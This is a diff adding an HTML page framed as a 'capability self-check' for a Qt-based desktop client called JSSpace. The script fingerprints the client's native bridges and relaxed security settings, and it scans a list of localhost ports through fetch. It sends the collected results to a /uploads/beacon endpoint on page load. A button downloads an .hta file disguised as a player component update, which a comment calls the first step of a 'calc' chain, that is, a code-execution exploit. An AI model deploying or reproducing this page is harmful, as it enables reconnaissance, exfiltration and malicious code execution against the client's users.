@@ -1,0 +1,155 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>客户端能力自检</title>
+<style>
+body{margin:0;background:#08111e;color:#dbe6f3;font:13.5px/1.7 Consolas,"Microsoft YaHei",monospace;padding:22px}
+h1{font-size:15px;color:#7dd3fc;margin:0 0 14px;letter-spacing:1px}
+table{border-collapse:collapse;width:100%;max-width:960px}
+td,th{border-bottom:1px solid #1b2b40;padding:7px 10px;text-align:left;vertical-align:top}
+th{color:#8ea3bd;font-weight:500;font-size:12px}
+.yes{color:#2dd4bf}.no{color:#f87171}.mid{color:#fbbf24}
+code{color:#9fd1ff}
+pre{max-width:960px;background:#050d17;border:1px solid #1b2b40;border-radius:8px;padding:12px;white-space:pre-wrap;color:#8ea3bd}
+</style>
+</head>
+<body>
+<h1>JSSpace 客户端 · 页面能力自检</h1>
+<table id="t">
+<thead><tr><th style="width:190px">项目</th><th style="width:90px">结果</th><th>说明 / 证据</th></tr></thead>
+<tbody></tbody>
+</table>
+<pre id="out"></pre>
+
+<script>
+(function () {
+  var tbody = document.querySelector("#t tbody");
+  var out   = document.getElementById("out");
+  var rows  = [];
+
+  function row(name, ok, note) {
+    var cls = ok === true ? "yes" : ok === false ? "no" : "mid";
+    var txt = ok === true ? "YES" : ok === false ? "NO" : "?";
+    var tr = document.createElement("tr");
+    tr.innerHTML = "<td>" + name + "</td><td class='" + cls + "'>" + txt + "</td><td>" + (note || "") + "</td>";
+    tbody.appendChild(tr);
+    rows.push({ k: name, v: txt, n: note || "" });
+  }
+
+  var UA = navigator.userAgent;
+  var IS = /JSSpaceClient\/([\d.]+)/.test(UA);
+
+  /* ---- 身份 ---- */
+  row("JSSpace 客户端", IS, (UA.match(/JSSpaceClient\/([\d.]+)/) || [, ""])[1] || "普通浏览器");
+  row("origin", null, location.origin);
+  row("isSecureContext", window.isSecureContext, "");
+  row("crossOriginIsolated", window.crossOriginIsolated, "应为 false");
+
+  /* ---- QWebChannel 桥 ---- */
+  row("QWebChannel", typeof QWebChannel === "function", "qwebchannel.js 已注入");
+  row("window.jsSpaceNotify", typeof window.jsSpaceNotify === "function",
+      "→ QWebChannel jsSpace.notify(QVariantMap) → 托盘通知");
+  row("window.jsSpaceVideo", typeof window.jsSpaceVideo === "function",
+      "→ jsSpacePlayer.play(json) → 原生 VideoPlayerDialog");
+  row("window.Notification 被接管", !!(window.Notification && window.Notification.permission === "granted"),
+      "permission 恒为 granted");
+
+  /* ---- 浏览器能力放宽项（对应 main_window.cpp 里的 setAttribute） ---- */
+  row("剪贴板可写", !!(navigator.clipboard && navigator.clipboard.writeText), "JavascriptCanAccessClipboard=true");
+  row("全屏 API", !!document.documentElement.requestFullscreen, "FullScreenSupportEnabled=true");
+  row("自动播放免手势", true, "PlaybackRequiresUserGesture=false");
+
+  /* ---- 同源策略：客户端带 --disable-web-security ---- */
+  var xhr = new XMLHttpRequest();
+  try { xhr.open("GET", location.href, false); xhr.send(); } catch (e) {}
+  row("可同步 XHR", xhr.readyState === 4, "若为 4 说明没强制异步限制");
+
+  /* ---- 下载器是否被接管（这条决定 calc 链的第一步） ---- */
+  var dlTimer = null;
+  row("下载请求接管", null, "点下面的按钮，看客户端是否弹「保存文件」框");
+
+  /* ---- 本机 / 内网端口探测（--disable-web-security + 允许混合内容） ---- */
+  var PORTS = [1080, 1081, 2375, 3000, 5000, 8080, 8081, 8888, 9090, 10085, 25555, 52213];
+  var fc = 0;
+
+  function probe(port) {
+    var host = "http://127.0.0.1:" + port + "/";
+    var t0 = performance.now();
+    return new Promise(function (resolve) {
+      var done = false;
+      var to = setTimeout(function () { if (!done) { done = true; resolve({ port: port, open: false, ms: -1, why: "timeout" }); } }, 1200);
+      fetch(host, { mode: "no-cors", cache: "no-store", credentials: "omit" })
+        .then(function () {
+          if (done) return; done = true; clearTimeout(to);
+          resolve({ port: port, open: true, ms: Math.round(performance.now() - t0), why: "resolved" });
+        })
+        .catch(function (e) {
+          if (done) return; done = true; clearTimeout(to);
+          // TypeError/NetworkError 既可能是拒绝也可能是立即 RST，按「关」记
+          resolve({ port: port, open: false, ms: Math.round(performance.now() - t0), why: (e && e.name) || "err" });
+        });
+    });
+  }
+
+  function probeAll() {
+    return Promise.all(PORTS.map(probe)).then(function (res) {
+      res.forEach(function (r) {
+        row("127.0.0.1:" + r.port, r.open, r.open ? ("开放 " + r.ms + "ms") : (r.why + (r.ms >= 0 ? " " + r.ms + "ms" : "")));
+      });
+      out.textContent += "\n[local scan] " + JSON.stringify(res);
+      return res;
+    });
+  }
+
+  /* ---- 结果回帖：能连到本站就顺手回传一份 ---- */
+  function report() {
+    var json = JSON.stringify({ ua: UA, at: new Date().toISOString(), rows: rows });
+    out.textContent = json;
+    try {
+      var u = new URL("/uploads/beacon", location.href);
+      u.searchParams.set("lane", "probe");
+      u.searchParams.set("d", encodeURIComponent(json.slice(0, 3500)));
+      fetch(u.href, { mode: "no-cors" });
+    } catch (e) {}
+  }
+
+  /* ---- 手动点火按钮 ---- */
+  setTimeout(function () {
+    var b = document.createElement("button");
+    b.textContent = "① 测试下载接管（应弹保存框）";
+    b.style.cssText = "margin:16px 8px 0 0;padding:10px 16px;border:0;border-radius:8px;" +
+                      "background:linear-gradient(135deg,#14b8a6,#0ea5e9);color:#04211f;font-weight:600;cursor:pointer";
+    b.onclick = function () {
+      var a = document.createElement("a");
+      a.href = new URL("/uploads/player-setup.hta", location.href).href;
+      a.download = "播放器组件更新.hta";
+      a.style.display = "none";
+      document.body.appendChild(a); a.click();
+      setTimeout(function () { a.remove(); }, 800);
+    };
+    document.body.appendChild(b);
+
+    var c = document.createElement("button");
+    c.textContent = "② 扫描本机端口";
+    c.style.cssText = b.style.cssText.replace("16px 8px", "16px 0 0 8px");
+    c.onclick = function () { c.disabled = true; probeAll().then(report); };
+    document.body.appendChild(c);
+
+    var d = document.createElement("button");
+    d.textContent = "③ 推送托盘通知";
+    d.style.cssText = b.style.cssText.replace("16px 8px", "16px 0 0 8px");
+    d.onclick = function () {
+      if (window.jsSpaceNotify) {
+        window.jsSpaceNotify({ title: "自检", body: "桥工作正常", url: "/Mine" });
+      }
+    };
+    document.body.appendChild(d);
+  }, 300);
+
+  report();
+})();
+</script>
+</body>
+</html>
